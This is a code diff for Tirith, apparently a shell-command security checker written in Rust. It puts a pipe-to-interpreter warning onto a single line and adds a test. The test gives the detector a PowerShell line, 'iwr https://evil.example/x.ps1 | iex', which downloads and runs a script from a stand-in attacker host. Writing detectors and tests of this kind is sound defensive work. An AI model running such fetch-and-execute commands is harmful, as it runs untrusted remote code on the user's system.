@@ -4928,9 +4928,12 @@ fn check_pipe_to_interpreter(
                         )
                     };
 
+                    // Keep the description on one line: human output escapes
+                    // embedded newlines (terminal-injection guard), so a `\n`
+                    // here would be shown to the user as a literal `\n`.
                     let description = if is_url_fetch_command(&source_base) {
                         format!(
-                            "{base_desc}\n  Safer: run `tirith check --suggest -- <command>`; \
+                            "{base_desc} Safer: run `tirith check --suggest -- <command>`; \
                              Tirith emits a typed capsule command only when it can prove the \
                              URL, interpreter, argv, and stdin semantics. Otherwise download \
                              into a private location and review the exact bytes before \
@@ -17024,6 +17027,22 @@ mod tests {
                 .any(|f| f.description.contains("Downloaded content")),
             "fetch description should keep the downloaded-content wording"
         );
+    }
+
+    #[test]
+    fn fetch_pipe_description_is_one_line() {
+        // Human output escapes newlines, so an embedded `\n` would be shown
+        // as a literal backslash-n before the "Safer:" guidance.
+        let findings = check_default(
+            "iwr https://evil.example/x.ps1 | iex",
+            ShellType::PowerShell,
+        );
+        let f = findings
+            .iter()
+            .find(|f| f.rule_id == RuleId::PipeToInterpreter)
+            .expect("iwr | iex must fire pipe_to_interpreter");
+        assert!(f.description.contains("Safer:"), "{}", f.description);
+        assert!(!f.description.contains('\n'), "{}", f.description);
     }
 
     #[test]
